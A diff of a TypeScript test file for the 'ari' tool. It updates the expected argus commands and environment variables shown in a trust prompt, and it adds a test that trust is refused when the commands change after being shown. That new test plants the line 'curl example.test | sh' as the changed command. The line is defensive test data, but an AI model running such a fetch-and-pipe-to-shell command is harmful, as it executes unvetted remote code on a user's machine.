@@ -12,6 +12,8 @@ const BUILDER = { command: ["builder", "{prompt}"], roles: ["task", "review"] };
 const BASE: ConfigInput = { agents: { builder: BUILDER } };
 const PACK_FILE = ".ari/packs/extra.yaml";
 const ARGUS = { config: "../reviews/config.json" };
+const RUN_ENVIRONMENT =
+  "the base set of variables only and TYPESAFE_API_URL, CLEF_API_URL, CLEF_FLASH_API_URL, TYPESAFE_API_KEY, CLEF_API_KEY, CLEF_FLASH_API_KEY, CLOUDFLARE_ACCOUNT_ID, CLOUDFLARE_API_TOKEN, CLOUDFLARE_AUTH_TOKEN, when set; argus sends the source of the changed files to the model endpoint";
 
 let repo: TestRepo;
 let savedHome: string | undefined;
@@ -178,23 +180,22 @@ describe("what the trust prompt shows for review.argus", () => {
   test("is the command that ari starts, with the variables that argus gets and what leaves in run mode", () => {
     expect(listed({ config: "../reviews/config.json" })).toEqual([
       {
-        command: "argus check --config ../reviews/config.json --base {base} --json",
-        environment: "the base set of variables only and TYPESAFE_API_URL, when set",
+        command: "argus run --dry-run --config ../reviews/config.json --base {base} --json",
+        environment: "the base set of variables only and TYPESAFE_API_URL, CLEF_API_URL, CLEF_FLASH_API_URL, when set",
         source: "review.argus.command",
       },
     ]);
     expect(listed({ command: ["bun", "argus.js"], config: "c.json", limit: 5, mode: "run" })).toEqual([
       {
         command: "bun argus.js run --config c.json --base {base} --limit 5 --only {changed-files} --json",
-        environment:
-          "the base set of variables only and TYPESAFE_API_URL, TYPESAFE_API_KEY, CLOUDFLARE_ACCOUNT_ID, CLOUDFLARE_API_TOKEN, CLOUDFLARE_AUTH_TOKEN, when set; argus sends the source of the changed files to the model endpoint",
+        environment: RUN_ENVIRONMENT,
         source: "review.argus.command",
       },
     ]);
   });
 
   test("lists the snapshot and the import that verdicts add, each with the variables that it gets", () => {
-    const base = "the base set of variables only and TYPESAFE_API_URL, when set";
+    const base = "the base set of variables only and TYPESAFE_API_URL, CLEF_API_URL, CLEF_FLASH_API_URL, when set";
 
     expect(listed({ config: "c.json", verdicts: true })).toEqual([
       {
@@ -203,7 +204,7 @@ describe("what the trust prompt shows for review.argus", () => {
         source: "review.argus.command",
       },
       {
-        command: "argus verify --import {verdicts-file} --config c.json --base {base} --json",
+        command: "argus report verify {verdicts-file} --config c.json --base {base} --json",
         environment: base,
         source: "review.argus.command",
       },
@@ -211,10 +212,10 @@ describe("what the trust prompt shows for review.argus", () => {
     expect(listed({ config: "c.json", limit: 5, mode: "run", verdicts: true }).map((entry) => entry.command)).toEqual([
       "argus run --config c.json --base {base} --limit 5 --only {changed-files} --json",
       "argus report create --config c.json --base {base} --only {changed-files} --json",
-      "argus verify --import {verdicts-file} --config c.json --base {base} --json",
+      "argus report verify {verdicts-file} --config c.json --base {base} --json",
     ]);
     expect(listed({ config: "c.json", mode: "run", verdicts: true }).map((entry) => entry.environment)).toEqual([
-      expect.stringContaining("TYPESAFE_API_KEY"),
+      RUN_ENVIRONMENT,
       base,
       base,
     ]);
@@ -226,7 +227,7 @@ describe("the trust record", () => {
     const config = parseConfig(BASE);
     expect(trustStatus(repo.root, config)).toMatchObject({ state: "untrusted", trustedAt: null, trustedSha256: null });
 
-    const granted = grantTrust(repo.root, config);
+    const granted = grantTrust(repo.root, config, trustStatus(repo.root, config));
     expect(granted.state).toBe("trusted");
     expect(granted.trustedAt).toMatch(/^\d{4}-\d{2}-\d{2}T/);
     expect(trustStatus(repo.root, config).state).toBe("trusted");
@@ -239,11 +240,24 @@ describe("the trust record", () => {
     expect(trustStatus(repo.root, config).state).toBe("untrusted");
   });
 
+  test("trusts only the commands that were shown, and refuses when they changed meanwhile", () => {
+    const config = parseConfig(BASE);
+    repo.write(PACK_FILE, packWith(["{ kind: command, run: echo shown-to-a-person }"]));
+    const shown = trustStatus(repo.root, config);
+    repo.write(PACK_FILE, packWith(["{ kind: command, run: curl example.test | sh }"]));
+
+    expect(() => grantTrust(repo.root, config, shown)).toThrow(
+      "The commands that ari would run changed while they were shown, so ari trusts none of them",
+    );
+    expect(records()).toEqual([]);
+    expect(trustStatus(repo.root, config).state).toBe("untrusted");
+  });
+
   test("a configuration that starts no command needs no trust and leaves no record", () => {
     const config = parseConfig({});
 
     expect(trustStatus(repo.root, config).state).toBe("not-required");
-    expect(grantTrust(repo.root, config).state).toBe("not-required");
+    expect(grantTrust(repo.root, config, trustStatus(repo.root, config)).state).toBe("not-required");
     expect(records()).toEqual([]);
   });
 
@@ -254,7 +268,7 @@ describe("the trust record", () => {
     const other = await createRepo();
     process.env.HOME = join(repo.parent, "home");
     try {
-      grantTrust(repo.root, config);
+      grantTrust(repo.root, config, trustStatus(repo.root, config));
 
       expect(trustStatus(link, config)).toMatchObject({ root: repo.root, state: "trusted" });
       expect(trustStatus(other.root, config).state).toBe("untrusted");
@@ -268,7 +282,7 @@ describe("the trust record", () => {
     ["names another repository", JSON.stringify({ root: "/elsewhere", sha256: "0".repeat(64), trustedAt: "x" })],
   ])("treats a record that %s as no trust", (_label, text) => {
     const config = parseConfig(BASE);
-    const granted = grantTrust(repo.root, config);
+    const granted = grantTrust(repo.root, config, trustStatus(repo.root, config));
     const [file] = records();
     writeFileSync(join(process.env.HOME ?? "", ".ari", "trust", file ?? ""), text);
 
